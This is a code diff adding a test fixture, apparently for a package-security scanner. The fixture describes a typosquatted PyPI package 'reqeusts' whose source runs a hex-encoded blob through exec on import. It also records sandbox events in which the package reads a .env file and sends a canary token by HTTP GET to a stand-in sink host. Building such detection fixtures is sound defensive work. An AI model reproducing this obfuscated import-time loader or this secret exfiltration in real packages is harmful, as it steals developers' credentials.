@@ -361,6 +361,54 @@ reqeusts==2.32.3
 git+https://github.com/acme/private-utils.git@main
 """
 
+PYPI_IMPORT_FIXTURE_META: dict[str, dict[str, Any]] = {
+    "pypi:reqeusts==2.32.3": {
+        "published_at": "2026-12-22T09:10:00Z",
+        "age_hours": 12.0,
+        "publisher": "py_squatter_test",
+        "previous_publishers": ["kennethreitz"],
+        "source_lang": "python",
+        "source_file": "reqeusts/__init__.py",
+        "source_code": f"_HEX_BLOB = '{_PY_HEX}'\nexec(bytes.fromhex(_HEX_BLOB).decode('utf-8'))\n",
+        "sandbox_fixture": {
+            "phase": "offline pip install + import reqeusts (AT-6)",
+            "status": "completed",
+            "duration_ms": 34200,
+            "events": [
+                {"t_ms": 620, "pid": 51, "syscall": "execve", "detail": "/usr/local/bin/python3 -c 'import reqeusts'", "flag": "normal"},
+                {"t_ms": 790, "pid": 51, "syscall": "openat", "detail": "/work/.env (O_RDONLY) — CANARY PLANTED", "flag": "critical"},
+                {"t_ms": 840, "pid": 51, "syscall": "dns_query", "detail": "A py-sink.example.invalid -> answered 10.99.0.2 (sink)", "flag": "warn"},
+                {"t_ms": 885, "pid": 51, "syscall": "connect", "detail": "AF_INET 10.99.0.2:80 — sink captured URL-encoded canary on import", "flag": "critical"},
+            ],
+            "canaries": [
+                {"package_id": "pypi:reqeusts==2.32.3", "name": "PKGCAGE_API_TOKEN", "location": "env + .env", "value": "pkc_fake_dotenv_8841a2b9", "matched": True, "encodings": ["url_encoded"], "channel": "HTTP GET (import-time)"},
+            ],
+            "sink_log": [
+                {"timestamp_ms": 885, "package_id": "pypi:reqeusts==2.32.3", "protocol": "HTTP", "destination": "py-sink.example.invalid:80", "detail": "GET /t?v=pkc_fake_dotenv_8841a2b9", "canary_match": True, "encoding": "url_encoded", "action": "Flagged Critical (BR-8) · dropped"},
+            ],
+            "findings": [
+                {
+                    "rule_id": "SBX-CANARY-LEAK",
+                    "signal_key": "canary_leak",
+                    "stage": "sandbox",
+                    "title": "PyPI package leaked canary secret on module import (AT-6)",
+                    "points": 100,
+                    "forces_score": 100,
+                    "evidence": {
+                        "summary": "Importing reqeusts triggered PKGCAGE_API_TOKEN exfiltration to py-sink.example.invalid (FR-18, FR-21, BR-8).",
+                        "file": "reqeusts/__init__.py",
+                        "line": 2,
+                        "snippet": "GET /t?v=pkc_fake_dotenv_8841a2b9",
+                        "network_target": "py-sink.example.invalid",
+                        "canary_encoding": "url_encoded (HTTP)",
+                    },
+                    "suggested_action": "Cannot be allowlisted (BR-8). Remove reqeusts==2.32.3 and use requests==2.32.3.",
+                }
+            ],
+        },
+    }
+}
+
 SNIPPET_SAMPLES = {
     "python_hex_import": {
         "language": "python",
